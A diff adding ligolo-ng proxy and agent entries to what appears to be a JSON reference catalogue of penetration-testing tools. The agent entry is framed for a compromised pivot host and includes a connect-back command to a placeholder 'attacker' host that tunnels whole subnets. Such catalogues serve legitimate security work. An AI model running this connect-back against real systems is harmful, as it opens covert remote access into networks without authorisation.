@@ -309,6 +309,91 @@
       "refs": [
         "https://nmap.org/ncat/"
       ]
+    },
+    {
+      "name": "ligolo-ng proxy",
+      "binary": "ligolo-proxy",
+      "category": "pivoting",
+      "prior": 0.7,
+      "description": "The operator side of ligolo-ng: a tun-interface pivoting server. Much faster than SOCKS chains — the agent connects out to it and routes whole subnets.",
+      "packages": {
+        "debian": "ligolo-ng"
+      },
+      "args": [
+        {
+          "flags": [
+            "-selfcert"
+          ],
+          "takes_arg": false,
+          "text": "use a self-signed TLS certificate"
+        },
+        {
+          "flags": [
+            "-laddr"
+          ],
+          "takes_arg": true,
+          "text": "listen address for agents, default 0.0.0.0:11616"
+        }
+      ],
+      "examples": [
+        {
+          "title": "start the proxy with a self-signed cert",
+          "cmd": "ligolo-proxy -selfcert"
+        }
+      ],
+      "inputs": "run before the agent connects",
+      "outputs": "an interactive console for sessions and routes",
+      "dependencies": [],
+      "errors": [],
+      "related": [
+        "ligolo-agent",
+        "chisel"
+      ],
+      "refs": [
+        "https://github.com/nicocha30/ligolo-ng"
+      ]
+    },
+    {
+      "name": "ligolo-ng agent",
+      "binary": "ligolo-agent",
+      "category": "pivoting",
+      "prior": 0.7,
+      "description": "Runs on the compromised pivot host: connects back to ligolo-proxy and joins the tun mesh so the operator routes through the target network.",
+      "packages": {
+        "debian": "ligolo-ng"
+      },
+      "args": [
+        {
+          "flags": [
+            "-connect"
+          ],
+          "takes_arg": true,
+          "text": "proxy address, host:port"
+        },
+        {
+          "flags": [
+            "-ignore-cert"
+          ],
+          "takes_arg": false,
+          "text": "skip certificate verification"
+        }
+      ],
+      "examples": [
+        {
+          "title": "connect back to the proxy",
+          "cmd": "ligolo-agent -connect attacker:11616 -ignore-cert"
+        }
+      ],
+      "inputs": "the proxy's address",
+      "outputs": "quiet session establishment, managed from the proxy console",
+      "dependencies": [],
+      "errors": [],
+      "related": [
+        "ligolo-proxy"
+      ],
+      "refs": [
+        "https://github.com/nicocha30/ligolo-ng"
+      ]
     }
   ]
 }
